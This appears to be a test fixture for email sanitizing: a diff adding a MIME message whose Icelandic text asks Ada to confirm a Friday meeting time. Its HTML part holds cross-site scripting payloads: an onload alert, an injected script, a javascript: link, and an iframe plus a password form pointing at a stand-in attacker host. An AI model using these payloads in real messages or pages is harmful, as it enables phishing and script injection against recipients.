@@ -1,0 +1,41 @@
+From: =?utf-8?q?Bjarni_Sigur=C3=B0sson?= <bjarni@example.net>
+To: Ada Okafor <ada@example.com>
+Subject: =?utf-8?q?Breytingar_=C3=A1_vaktaplani?=
+Date: Tue, 22 Jul 2025 13:04:00 +0900
+Message-ID: <00010.a593167c@mail.example.com>
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="=_ufr_00010_a"
+
+--=_ufr_00010_a
+Content-Type: text/plain; charset="utf-8"
+Content-Transfer-Encoding: quoted-printable
+
+S=C3=A6l/l Ada,
+
+Getur =C3=BE=C3=BA sta=C3=B0fest t=C3=ADmann fyrir f=C3=B6studaginn? Vi=C3=
+=B0 hittumst vi=C3=B0 a=C3=B0alinnganginn klukkan n=C3=ADu.
+
+Kve=C3=B0ja,
+Bjarni Sigur=C3=B0sson
+--=_ufr_00010_a
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: quoted-printable
+
+<!DOCTYPE html>
+<html><head><meta charset=3D"utf-8"></head>
+<body onload=3D"alert(1)" style=3D"font-family: Arial, sans-serif; font-siz=
+e: 14px; color: #222">
+<p>S=C3=A6l/l Ada,</p>
+<p>Getur =C3=BE=C3=BA sta=C3=B0fest t=C3=ADmann fyrir f=C3=B6studaginn? Vi=
+=C3=B0 hittumst vi=C3=B0 a=C3=B0alinnganginn klukkan n=C3=ADu.</p>
+<p>Kve=C3=B0ja,<br>
+Bjarni Sigur=C3=B0sson</p>
+<p><a href=3D"https://www.example.org/docs/5892">Open in the portal</a></p>
+<script>document.title=3D"pwned"</script>
+<form action=3D"https://evil.example.net/steal"><input name=3D"pw"></form>
+<iframe src=3D"https://evil.example.net/frame" width=3D"300" height=3D"80">=
+</iframe>
+<p><a href=3D"javascript:alert(2)">Claim your prize</a></p>
+</body></html>
+
+--=_ufr_00010_a--
